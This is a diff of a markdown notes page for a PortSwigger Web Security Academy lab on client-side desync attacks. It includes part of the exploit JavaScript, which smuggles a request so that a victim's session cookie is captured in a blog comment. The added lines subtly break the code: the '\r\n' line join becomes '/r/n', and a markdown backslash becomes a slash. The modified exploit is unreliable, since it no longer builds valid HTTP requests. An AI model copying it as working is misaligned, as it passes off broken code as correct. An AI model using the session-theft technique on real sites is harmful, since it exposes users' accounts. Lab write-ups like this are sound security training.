@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Client-Side Desync notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: arrow-right-arrow-left
@@ -27,7 +27,7 @@ layout:
 
 {% embed URL="https://portswigger.net/web-security/request-smuggling/browser/client-side-desync/lab-client-side-desync" %}
 
-This lab is vulnerable to client-side desynchronization attacks because the server ignores the  Content-Length  header for some endpoints. This weakness allows the victim's browser to disclose its session cookie. \
+This lab is vulnerable to client-side desynchronization attacks because the server ignores the  Content-Length  header for some endpoints. This weakness allows the victim's browser to disclose its session cookie. /
 Lab objective:
 
 1. Identify a client-side desynchronization vector with Burp, then check that it is reproducible in the browser.
@@ -106,7 +106,7 @@ smuggledRequest = [
     "Content-Length: 850",
     "",
     "csrf=5eEtViEnAhAKWZz68JwV8leC2rJYFIAf&postId=4&name=test&email=test@test.com&website=https://test.com&comment=test"
-].join('\r\n')
+].join('/r/n')
 
 fetch("https://0a69005a041eb75c828761ef00630000.h1-web-security-academy.net", {
     method: "POST",
